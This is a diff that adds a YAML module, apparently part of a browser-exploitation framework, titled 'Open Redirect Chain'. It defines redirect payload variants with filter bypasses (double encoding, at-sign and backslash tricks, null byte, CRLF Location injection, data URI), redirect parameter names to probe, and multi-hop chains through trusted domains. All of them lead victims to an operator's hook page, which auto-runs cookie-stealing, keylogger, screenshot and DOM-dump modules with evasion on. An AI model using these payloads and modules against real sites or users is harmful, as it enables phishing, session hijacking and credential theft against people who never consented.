@@ -1,0 +1,109 @@
+name: Open Redirect Chain
+description: Open redirect chains that land on hook page via common redirect parameters
+type: injection
+version: "1.0"
+
+payload:
+  variants:
+    - name: direct_redirect
+      code: "{vulnerable_url}?redirect={hook_url}"
+      context: [url_parameter]
+      stealth: medium
+
+    - name: double_encoded_redirect
+      code: "{vulnerable_url}?url={hook_url|double_url_encode}"
+      context: [url_parameter]
+      stealth: high
+
+    - name: protocol_relative
+      code: "{vulnerable_url}?next=//{operator_domain}/hook"
+      context: [url_parameter]
+      stealth: high
+
+    - name: backslash_bypass
+      code: "{vulnerable_url}?redirect=https://{trusted_domain}\\@{operator_domain}/hook"
+      context: [url_parameter]
+      stealth: high
+
+    - name: at_sign_bypass
+      code: "{vulnerable_url}?url=https://{trusted_domain}@{operator_domain}/hook"
+      context: [url_parameter]
+      stealth: medium
+
+    - name: fragment_bypass
+      code: "{vulnerable_url}?return=https://{operator_domain}/hook#{trusted_domain}"
+      context: [url_parameter]
+      stealth: medium
+
+    - name: null_byte_bypass
+      code: "{vulnerable_url}?dest=https://{trusted_domain}%00.{operator_domain}/hook"
+      context: [url_parameter]
+      stealth: high
+
+    - name: data_uri_chain
+      code: "{vulnerable_url}?redirect=data:text/html;base64,{hook_page_b64}"
+      context: [url_parameter]
+      stealth: low
+
+    - name: crlf_header_redirect
+      code: "{vulnerable_url}?q=%0d%0aLocation:%20{hook_url}"
+      context: [url_parameter]
+      stealth: medium
+
+  parameter_patterns:
+    - name: url
+      patterns: ["url", "URL", "Url"]
+    - name: redirect
+      patterns: ["redirect", "redirect_uri", "redirect_url", "redirectUrl"]
+    - name: return
+      patterns: ["return", "returnTo", "return_url", "returnUrl"]
+    - name: next
+      patterns: ["next", "nextUrl", "next_url"]
+    - name: destination
+      patterns: ["dest", "destination", "dst"]
+    - name: continue
+      patterns: ["continue", "continueUrl", "continue_url"]
+    - name: target
+      patterns: ["target", "targetUrl", "target_url"]
+    - name: rurl
+      patterns: ["rurl", "rURL"]
+    - name: callback
+      patterns: ["callback", "callback_url", "callbackUrl"]
+    - name: go
+      patterns: ["go", "goto", "go_to"]
+    - name: out
+      patterns: ["out", "outurl", "out_url"]
+    - name: view
+      patterns: ["view", "viewUrl"]
+    - name: login
+      patterns: ["login", "login_url", "loginUrl"]
+    - name: link
+      patterns: ["link", "linkurl"]
+    - name: service
+      patterns: ["service", "svc"]
+
+  chain_strategies:
+    - name: single_hop
+      description: "Direct redirect to hook page"
+      hops: 1
+    - name: double_hop
+      description: "Redirect through trusted intermediate to hook page"
+      hops: 2
+    - name: trusted_chain
+      description: "Chain multiple open redirects on trusted domains"
+      hops: 3
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/keylogger
+
+  delayed_modules:
+    - delay: 30
+      module: spy/screenshot
+    - delay: 120
+      module: recon/dom_dump
+
+  persistence: false
+  evasion: true
